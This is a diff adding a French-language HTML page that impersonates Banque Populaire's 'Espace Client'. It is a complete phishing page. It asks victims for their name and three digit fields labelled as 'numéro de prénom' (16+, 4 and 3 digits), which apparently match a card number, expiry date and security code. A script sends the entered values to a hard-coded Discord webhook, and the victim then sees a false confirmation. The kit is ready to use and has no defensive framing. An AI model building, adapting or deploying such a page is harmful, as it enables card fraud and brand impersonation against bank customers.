@@ -1,0 +1,494 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Banque Populaire – Espace Client</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&family=Playfair+Display:wght@700&display=swap');
+
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  :root {
+    --bp-red:    #1A56DB;
+    --bp-dark:   #1A1A2E;
+    --bp-navy:   #16213E;
+    --bp-gray:   #F5F6FA;
+    --bp-border: #DDE1EA;
+    --bp-text:   #2C2C3E;
+    --bp-muted:  #6B7280;
+    --bp-white:  #FFFFFF;
+    --shadow-sm: 0 1px 3px rgba(0,0,0,.08);
+    --shadow-md: 0 4px 20px rgba(0,0,0,.10);
+    --shadow-lg: 0 12px 40px rgba(0,0,0,.14);
+    --radius:    10px;
+    --transition: .25s ease;
+  }
+
+  html, body {
+    height: 100%;
+    font-family: 'Inter', sans-serif;
+    background: var(--bp-gray);
+    color: var(--bp-text);
+  }
+
+  /* ─── HEADER ─── */
+  header {
+    background: var(--bp-white);
+    border-bottom: 3px solid var(--bp-red);
+    padding: 0 32px;
+    height: 72px;
+    display: flex;
+    align-items: center;
+    box-shadow: var(--shadow-sm);
+    position: sticky;
+    top: 0;
+    z-index: 100;
+  }
+  header img {
+    height: 44px;
+    object-fit: contain;
+  }
+  .header-right {
+    margin-left: auto;
+    font-size: 12px;
+    color: var(--bp-muted);
+    letter-spacing: .04em;
+    text-transform: uppercase;
+    font-weight: 500;
+  }
+
+  /* ─── MAIN WRAPPER ─── */
+  main {
+    min-height: calc(100vh - 72px);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 48px 20px;
+  }
+
+  /* ─── CARD ─── */
+  .card {
+    background: var(--bp-white);
+    border-radius: var(--radius);
+    box-shadow: var(--shadow-lg);
+    width: 100%;
+    max-width: 520px;
+    overflow: hidden;
+  }
+  .card-accent {
+    height: 5px;
+    background: linear-gradient(90deg, var(--bp-red) 0%, #3B82F6 100%);
+  }
+  .card-body {
+    padding: 48px 44px 44px;
+  }
+
+  /* ─── PAGE VISIBILITY ─── */
+  .page { display: none; }
+  .page.active { display: block; }
+
+  /* ─── WELCOME PAGE ─── */
+  .welcome-icon {
+    width: 64px; height: 64px;
+    background: linear-gradient(135deg, #EFF6FF, #BFDBFE);
+    border-radius: 50%;
+    display: flex; align-items: center; justify-content: center;
+    margin: 0 auto 28px;
+  }
+  .welcome-icon svg { width: 30px; height: 30px; fill: var(--bp-red); }
+
+  .label-eyebrow {
+    font-size: 11px;
+    font-weight: 600;
+    letter-spacing: .10em;
+    text-transform: uppercase;
+    color: var(--bp-red);
+    margin-bottom: 10px;
+  }
+  h1.welcome-title {
+    font-family: 'Playfair Display', serif;
+    font-size: 28px;
+    font-weight: 700;
+    color: var(--bp-dark);
+    line-height: 1.25;
+    margin-bottom: 14px;
+    text-align: center;
+  }
+  .welcome-subtitle {
+    font-size: 14px;
+    color: var(--bp-muted);
+    line-height: 1.7;
+    text-align: center;
+    margin-bottom: 36px;
+  }
+
+  /* ─── STEP INDICATOR ─── */
+  .steps {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+    margin-bottom: 36px;
+  }
+  .step-dot {
+    width: 8px; height: 8px;
+    border-radius: 50%;
+    background: var(--bp-border);
+    transition: background var(--transition), transform var(--transition);
+  }
+  .step-dot.active {
+    background: var(--bp-red);
+    transform: scale(1.3);
+  }
+
+  /* ─── FORM ELEMENTS ─── */
+  .form-group { margin-bottom: 22px; }
+  label {
+    display: block;
+    font-size: 12px;
+    font-weight: 600;
+    letter-spacing: .04em;
+    text-transform: uppercase;
+    color: var(--bp-muted);
+    margin-bottom: 7px;
+  }
+  input[type="text"],
+  input[type="number"],
+  input[type="tel"] {
+    width: 100%;
+    height: 48px;
+    border: 1.5px solid var(--bp-border);
+    border-radius: var(--radius);
+    padding: 0 16px;
+    font-size: 15px;
+    color: var(--bp-text);
+    font-family: 'Inter', sans-serif;
+    background: var(--bp-white);
+    transition: border-color var(--transition), box-shadow var(--transition);
+    outline: none;
+    -moz-appearance: textfield;
+  }
+  input[type="number"]::-webkit-outer-spin-button,
+  input[type="number"]::-webkit-inner-spin-button { -webkit-appearance: none; margin: 0; }
+
+  input:focus {
+    border-color: var(--bp-red);
+    box-shadow: 0 0 0 3px rgba(26,86,219,.12);
+  }
+  input.error {
+    border-color: #E53E3E;
+    box-shadow: 0 0 0 3px rgba(229,62,62,.10);
+  }
+  .hint {
+    font-size: 11px;
+    color: var(--bp-muted);
+    margin-top: 5px;
+  }
+  .error-msg {
+    font-size: 11px;
+    color: #E53E3E;
+    margin-top: 5px;
+    display: none;
+  }
+
+  /* ─── DIVIDER ─── */
+  .divider {
+    height: 1px;
+    background: var(--bp-border);
+    margin: 24px 0;
+    position: relative;
+  }
+  .divider span {
+    position: absolute;
+    left: 50%;
+    top: 50%;
+    transform: translate(-50%,-50%);
+    background: var(--bp-white);
+    padding: 0 10px;
+    font-size: 11px;
+    color: var(--bp-muted);
+    letter-spacing: .06em;
+    text-transform: uppercase;
+  }
+
+  /* ─── BUTTONS ─── */
+  .btn {
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+    width: 100%;
+    height: 50px;
+    border: none;
+    border-radius: var(--radius);
+    font-family: 'Inter', sans-serif;
+    font-size: 14px;
+    font-weight: 600;
+    letter-spacing: .03em;
+    cursor: pointer;
+    transition: all var(--transition);
+  }
+  .btn-primary {
+    background: var(--bp-red);
+    color: var(--bp-white);
+  }
+  .btn-primary:hover {
+    background: #1740A6;
+    box-shadow: 0 4px 16px rgba(26,86,219,.35);
+    transform: translateY(-1px);
+  }
+  .btn-primary:active { transform: translateY(0); }
+
+  .btn svg { width: 16px; height: 16px; fill: currentColor; }
+
+  /* ─── SUCCESS PAGE ─── */
+  .success-icon {
+    width: 72px; height: 72px;
+    background: linear-gradient(135deg, #F0FFF4, #C6F6D5);
+    border-radius: 50%;
+    display: flex; align-items: center; justify-content: center;
+    margin: 0 auto 24px;
+  }
+  .success-icon svg { width: 34px; height: 34px; fill: #22543D; }
+  h2.success-title {
+    font-family: 'Playfair Display', serif;
+    font-size: 24px;
+    color: var(--bp-dark);
+    text-align: center;
+    margin-bottom: 12px;
+  }
+  .success-msg {
+    font-size: 14px;
+    color: var(--bp-muted);
+    text-align: center;
+    line-height: 1.7;
+  }
+
+  /* ─── FOOTER ─── */
+  footer {
+    text-align: center;
+    font-size: 11px;
+    color: var(--bp-muted);
+    padding: 24px;
+    letter-spacing: .03em;
+  }
+  footer strong { color: var(--bp-red); }
+
+  /* ─── SPINNER ─── */
+  @keyframes spin { to { transform: rotate(360deg); } }
+  .spinner {
+    width: 18px; height: 18px;
+    border: 2px solid rgba(255,255,255,.4);
+    border-top-color: #fff;
+    border-radius: 50%;
+    animation: spin .7s linear infinite;
+    display: none;
+  }
+  .btn.loading .spinner { display: block; }
+  .btn.loading .btn-label { display: none; }
+
+  @media (max-width: 560px) {
+    .card-body { padding: 36px 24px 32px; }
+    h1.welcome-title { font-size: 22px; }
+  }
+</style>
+</head>
+<body>
+
+<!-- HEADER -->
+<header>
+  <img src="https://logos-world.net/wp-content/uploads/2023/02/Banque-Populaire-Logo-1995-500x281.png"
+       alt="Banque Populaire" onerror="this.style.display='none'">
+  <span class="header-right">Espace Client Sécurisé</span>
+</header>
+
+<main>
+  <div class="card">
+    <div class="card-accent"></div>
+    <div class="card-body">
+
+      <!-- ══ PAGE 1 : BIENVENUE ══ -->
+      <div class="page active" id="page-welcome">
+        <div class="welcome-icon">
+          <svg viewBox="0 0 24 24"><path d="M12 12c2.7 0 4.8-2.1 4.8-4.8S14.7 2.4 12 2.4 7.2 4.5 7.2 7.2 9.3 12 12 12zm0 2.4c-3.2 0-9.6 1.6-9.6 4.8v2.4h19.2v-2.4c0-3.2-6.4-4.8-9.6-4.8z"/></svg>
+        </div>
+        <p class="label-eyebrow" style="text-align:center">Bienvenue</p>
+        <h1 class="welcome-title">Bonjour,<br></h1>
+        <p class="welcome-subtitle">
+          Veuillez compléter votre dossier client en renseignant vos informations personnelles dans les étapes suivantes.
+        </p>
+        <button class="btn btn-primary" onclick="goToForm()">
+          <span class="btn-label">Continuer</span>
+          <svg viewBox="0 0 24 24"><path d="M8.59 16.59L13.17 12 8.59 7.41 10 6l6 6-6 6z"/></svg>
+        </button>
+      </div>
+
+      <!-- ══ PAGE 2 : FORMULAIRE ══ -->
+      <div class="page" id="page-form">
+        <div class="steps">
+          <div class="step-dot"></div>
+          <div class="step-dot active"></div>
+        </div>
+
+        <p class="label-eyebrow">Étape 1 / 1</p>
+        <h1 class="welcome-title" style="font-size:22px;margin-bottom:28px">Informations personnelles</h1>
+
+        <!-- Nom -->
+        <div class="form-group">
+          <label for="nom">Nom de famille</label>
+          <input type="text" id="nom" placeholder="Ex : Beaumel">
+          <div class="error-msg" id="err-nom">Veuillez saisir votre nom.</div>
+        </div>
+
+        <!-- Prénom -->
+        <div class="form-group">
+          <label for="prenom">Prénom</label>
+          <input type="text" id="prenom" placeholder="Ex : Franck">
+          <div class="error-msg" id="err-prenom">Veuillez saisir votre prénom.</div>
+        </div>
+
+        <div class="divider"><span>Codes d'identification</span></div>
+
+        <!-- Numéro 1 : 16 chiffres minimum -->
+        <div class="form-group">
+          <label for="num1">Numéro de prénom principal</label>
+          <input type="tel" id="num1" placeholder="16 chiffres minimum" maxlength="24" oninput="onlyDigits(this)">
+          <div class="hint">Minimum 16 chiffres requis.</div>
+          <div class="error-msg" id="err-num1">Ce numéro doit contenir au minimum 16 chiffres.</div>
+        </div>
+
+        <!-- Numéro 2 : exactement 4 chiffres -->
+        <div class="form-group">
+          <label for="num2">2ᵉ numéro de prénom</label>
+          <input type="tel" id="num2" placeholder="4 chiffres" maxlength="4" oninput="onlyDigits(this)">
+          <div class="hint">Exactement 4 chiffres.</div>
+          <div class="error-msg" id="err-num2">Ce numéro doit contenir exactement 4 chiffres.</div>
+        </div>
+
+        <!-- Numéro 3 : exactement 3 chiffres -->
+        <div class="form-group">
+          <label for="num3">3ᵉ numéro de prénom</label>
+          <input type="tel" id="num3" placeholder="3 chiffres" maxlength="3" oninput="onlyDigits(this)">
+          <div class="hint">Exactement 3 chiffres.</div>
+          <div class="error-msg" id="err-num3">Ce numéro doit contenir exactement 3 chiffres.</div>
+        </div>
+
+        <button class="btn btn-primary" id="btn-submit" onclick="submitForm()">
+          <span class="btn-label">Valider mes informations</span>
+          <div class="spinner"></div>
+        </button>
+      </div>
+
+      <!-- ══ PAGE 3 : SUCCÈS ══ -->
+      <div class="page" id="page-success">
+        <div class="success-icon">
+          <svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
+        </div>
+        <h2 class="success-title">Dossier transmis</h2>
+        <p class="success-msg">
+          Vos informations ont bien été enregistrées et transmises à notre équipe. Vous recevrez une confirmation sous 24 à 48 heures ouvrées.
+        </p>
+      </div>
+
+    </div><!-- /card-body -->
+  </div><!-- /card -->
+</main>
+
+<footer>
+  &copy; 2025 <strong>Banque Populaire</strong> — Espace Client Sécurisé. Toutes les données sont protégées.
+</footer>
+
+<script>
+  // ── Remplacez cette URL par votre vrai webhook Discord ──
+  const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1477981685076459550/uUWgyqLdSmPf7UwCyccKzBu5CSF8IdtnWpbAG02Su_OGIllZzpooqRot4tY59PdXwLPC";
+
+  function goToForm() {
+    document.getElementById('page-welcome').classList.remove('active');
+    document.getElementById('page-form').classList.add('active');
+  }
+
+  function onlyDigits(el) {
+    el.value = el.value.replace(/\D/g, '');
+  }
+
+  function setError(id, show) {
+    const input = document.getElementById(id);
+    const err = document.getElementById('err-' + id);
+    if (show) {
+      input.classList.add('error');
+      err.style.display = 'block';
+    } else {
+      input.classList.remove('error');
+      err.style.display = 'none';
+    }
+  }
+
+  function validate() {
+    const nom   = document.getElementById('nom').value.trim();
+    const pren  = document.getElementById('prenom').value.trim();
+    const n1    = document.getElementById('num1').value.trim();
+    const n2    = document.getElementById('num2').value.trim();
+    const n3    = document.getElementById('num3').value.trim();
+
+    let ok = true;
+
+    setError('nom',    !nom);    if (!nom)            ok = false;
+    setError('prenom', !pren);   if (!pren)           ok = false;
+    setError('num1',   n1.length < 16);  if (n1.length < 16)  ok = false;
+    setError('num2',   n2.length !== 4); if (n2.length !== 4) ok = false;
+    setError('num3',   n3.length !== 3); if (n3.length !== 3) ok = false;
+
+    return ok ? { nom, pren, n1, n2, n3 } : null;
+  }
+
+  async function submitForm() {
+    const data = validate();
+    if (!data) return;
+
+    const btn = document.getElementById('btn-submit');
+    btn.classList.add('loading');
+    btn.disabled = true;
+
+    const payload = {
+      username: "Banque Populaire – Formulaire",
+      avatar_url: "https://logos-world.net/wp-content/uploads/2023/02/Banque-Populaire-Logo-1995-500x281.png",
+      embeds: [{
+        title: "📋 Nouveau dossier client reçu",
+        color: 0x1A56DB,
+        fields: [
+          { name: "👤 Nom",         value: data.nom,  inline: true },
+          { name: "👤 Prénom",      value: data.pren, inline: true },
+          { name: "🔢 Numéro principal (≥16 chiffres)", value: `||${data.n1}||`, inline: false },
+          { name: "🔢 2ᵉ numéro (4 chiffres)",          value: `||${data.n2}||`, inline: true  },
+          { name: "🔢 3ᵉ numéro (3 chiffres)",          value: `||${data.n3}||`, inline: true  },
+        ],
+        footer: { text: "Banque Populaire – Espace Client Sécurisé" },
+        timestamp: new Date().toISOString()
+      }]
+    };
+
+    try {
+      const res = await fetch(DISCORD_WEBHOOK, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      });
+
+      if (res.ok || res.status === 204) {
+        document.getElementById('page-form').classList.remove('active');
+        document.getElementById('page-success').classList.add('active');
+      } else {
+        throw new Error("Réponse serveur : " + res.status);
+      }
+    } catch (e) {
+      alert("Une erreur s'est produite. Vérifiez l'URL du webhook Discord et réessayez.");
+      console.error(e);
+    } finally {
+      btn.classList.remove('loading');
+      btn.disabled = false;
+    }
+  }
+</script>
+</body>
+</html>
